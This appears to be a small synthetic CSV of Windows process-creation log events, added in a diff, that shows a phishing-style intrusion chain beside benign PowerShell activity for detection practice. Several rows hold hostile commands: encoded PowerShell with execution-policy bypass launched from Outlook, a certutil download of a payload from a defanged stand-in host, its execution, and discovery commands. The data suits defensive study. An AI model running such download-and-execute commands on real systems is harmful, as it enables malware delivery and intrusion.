@@ -1,0 +1,7 @@
+timestamp,hostname,user,event_id,parent_process,process_name,command_line,process_path,severity,notes
+2026-06-03T07:58:12Z,WIN-HR-003,hr_user,4688,explorer.exe,powershell.exe,powershell.exe Get-Date,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,Low,Expected user activity
+2026-06-03T08:14:44Z,WIN-MKT-024,marketing_user,4688,OUTLOOK.EXE,powershell.exe,powershell.exe -NoProfile -ExecutionPolicy Bypass -EncodedCommand SQBFAFgA...,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,High,Suspicious PowerShell launched by Outlook
+2026-06-03T08:15:09Z,WIN-MKT-024,marketing_user,4688,powershell.exe,certutil.exe,certutil.exe -urlcache -split -f hxxp://example-update-security[.]com/update.dat C:\Users\marketing_user\AppData\Local\Temp\update.exe,C:\Windows\System32\certutil.exe,High,Suspicious download utility
+2026-06-03T08:15:40Z,WIN-MKT-024,marketing_user,4688,powershell.exe,update.exe,C:\Users\marketing_user\AppData\Local\Temp\update.exe,C:\Users\marketing_user\AppData\Local\Temp\update.exe,High,Suspicious executable from Temp
+2026-06-03T08:16:14Z,WIN-MKT-024,marketing_user,4688,update.exe,cmd.exe,cmd.exe /c whoami && hostname,C:\Windows\System32\cmd.exe,Medium,Follow-on discovery command
+2026-06-03T09:22:31Z,WIN-FIN-011,finance_user,4688,explorer.exe,powershell.exe,powershell.exe Get-Process,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,Low,Normal PowerShell command
